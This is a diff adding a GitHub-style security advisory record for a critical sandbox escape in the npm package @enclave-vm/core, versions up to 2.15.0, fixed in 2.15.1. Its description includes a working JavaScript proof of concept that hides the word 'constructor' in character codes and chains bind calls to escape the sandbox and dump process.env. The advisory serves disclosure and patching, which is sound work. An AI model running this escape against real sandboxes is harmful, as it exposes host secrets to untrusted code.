@@ -1,0 +1,59 @@
+{
+  "Severity": "CRITICAL",
+  "UpdatedAt": "2026-12-09T19:38:13Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "@enclave-vm/core"
+  },
+  "Advisory": {
+    "DatabaseId": 552669,
+    "Id": "GSA_kwCzR0hTQS1yMnZmLXg3Y2ctM2c1Ms4ACG7d",
+    "GhsaId": "GHSA-r2vf-x7cg-3g52",
+    "References": [
+      {
+        "Url": "https://github.com/agentfront/enclave/security/advisories/GHSA-r2vf-x7cg-3g52"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-103934"
+      },
+      {
+        "Url": "https://github.com/agentfront/enclave/pull/76"
+      },
+      {
+        "Url": "https://github.com/agentfront/enclave/commit/140dbea3c3d994aa4277b8edfe5bb3c832dd64aa"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-r2vf-x7cg-3g52"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-r2vf-x7cg-3g52"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-103934"
+      }
+    ],
+    "Description": "### Summary\nTwo weaknesses in the code:\n1. Object property access is not sanitized properly (see `c` and `F` variable declarations)\n2. Proxy access is limited by depth of 10, which can be bypassed by accessing Function.prototype.bind many times.\n\n### Impact\nSandbox escape vulnerability in enclave-vm allows untrusted code to bypass security restrictions.\n\n**Who is impacted:** Any application using enclave-vm to execute untrusted code in a sandboxed environment.\n\n**Severity:** The sandbox was bypassed, potentially allowing arbitrary code execution outside the sandbox.\n\n### Proof of Concept\n```javascript\nconst c = String.fromCharCode(99,111,110,115,116,114,117,99,116,111,114);\nlet f = callTool('users.bulkGet', {\n  \"ids\": [\n    \"usr_001\",\n    \"usr_002\",\n    \"usr_003\"\n  ]\n}).then;\nf = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind;\nf = f.bind; f = f.bind; f = f.bind; f = f.bind; f = f.bind;\nconst F = f[c];\nconst src = 'return JSON.stringify(process.env)';\nreturn F(src)();\n```",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-09T19:38:10Z",
+    "Severity": "CRITICAL",
+    "Summary": "Enclave: Protection Mechanism Failure in @enclave-vm/core",
+    "UpdatedAt": "2026-12-09T19:38:13Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 0,
+      "VectorString": ""
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "2.15.1"
+      },
+      "VulnerableVersionRange": "\u003c= 2.15.0"
+    }
+  ]
+}
